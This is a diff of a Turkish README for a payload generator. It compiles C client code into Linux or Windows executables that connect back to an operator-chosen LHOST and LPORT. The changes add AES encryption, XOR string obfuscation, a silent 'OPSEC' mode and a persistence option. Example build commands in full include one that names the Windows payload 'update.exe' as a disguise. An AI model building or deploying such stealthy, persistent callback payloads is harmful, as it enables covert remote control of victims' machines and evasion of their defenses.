@@ -11,10 +11,10 @@ Bu generator, C kodlarını ayrı klasörlere kopyalamaz (kod tekrarı / duplica
 Doğrudan ana projedeki orijinal C kodlarını (`src/main_client.c`, `src/client/client.c`, `src/common/*.c`)
 girdi olarak kullanır.
 
-Operatörün belirlediği `LHOST`, `LPORT`, `SILENT_MODE` gibi değerler, C önişlemcisine
+Operatörün belirlediği `LHOST`, `LPORT`, `SILENT_MODE`, `ENABLE_CRYPTO` gibi değerler, C önişlemcisine
 (Preprocessor) `-D` bayrakları aracılığıyla derleme anında doğrudan enjekte edilir:
 ```bash
-gcc -DDEFAULT_HOST="\"192.168.1.50\"" -DDEFAULT_PORT=4444 -DSILENT_MODE ...
+gcc -Wall -Wextra -Iinclude -O2 -s -DDEFAULT_HOST="192.168.1.50" -DDEFAULT_PORT=4444 -DSILENT_MODE ...
 ```
 
 ---
@@ -25,10 +25,10 @@ gcc -DDEFAULT_HOST="\"192.168.1.50\"" -DDEFAULT_PORT=4444 -DSILENT_MODE ...
 generator/
 ├── builder.py              # Ana giriş noktası ve CLI arayüzü
 ├── core/
-│   ├── __init__.py         # Paket tanımlayıcısı
+│   ├── __init__.py         # Core alt paket tanımlayıcısı
 │   ├── compiler.py         # gcc ve mingw derleme işlemleri (Single-Source)
-│   ├── config_patcher.py   # -D makro bayrakları oluşturucu
-│   └── obfuscator.py       # XOR dizgi gizleme ve maskeleme
+│   ├── config_patcher.py   # -D makro bayrakları oluşturucu & girdi doğrulayıcı
+│   └── obfuscator.py       # XOR dizgi gizleme ve C dizi üreteci
 ├── output/
 │   └── .gitkeep            # Üretilen payload'ların konumu (gitignore korumalı)
 ├── requirements.txt        # Python bağımlılıkları (rich, colorama)
@@ -48,11 +48,12 @@ pip install -r requirements.txt
 
 ### Sistem Derleme Araçları
 
-- **Linux Hedef:** `gcc`, `strip`, `make`
+- **Linux Hedef:** `gcc`, `strip`, `make`, `libssl-dev`, `zlib1g-dev`
 - **Windows Hedef (MinGW Cross-Compile):**
   ```bash
   sudo apt install gcc-mingw-w64
   ```
+  *Not: Windows cross-compilation için MinGW uyumlu OpenSSL (`libcrypto`) ve `zlib` kütüphanelerinin kurulu olması gerekir.*
 
 ---
 
@@ -61,13 +62,16 @@ pip install -r requirements.txt
 ### 1. Komut Satırı (CLI) Modu
 
 ```bash
-# Linux için belirtilen IP ve port ile payload üret
+# Standart Linux sessiz mod (OPSEC) payload üretimi
 python3 builder.py --lhost 192.168.1.50 --lport 4444 --os linux
 
-# Windows için .exe üret
-python3 builder.py --lhost 10.0.0.5 --lport 8080 --os windows --output output/payload.exe
+# Debug / Test amaçlı logları açık Linux payload üretimi
+python3 builder.py --lhost 127.0.0.1 --lport 5099 --no-silent --crypto
 
-# Yardım menüsü
+# Windows için AES şifreli ve kalıcılık özellikli .exe üretimi
+python3 builder.py --lhost 10.0.0.5 --lport 8080 --os windows --crypto --persistence --output output/update.exe
+
+# Yardım menüsü ve tüm bayraklar
 python3 builder.py --help
 ```
 
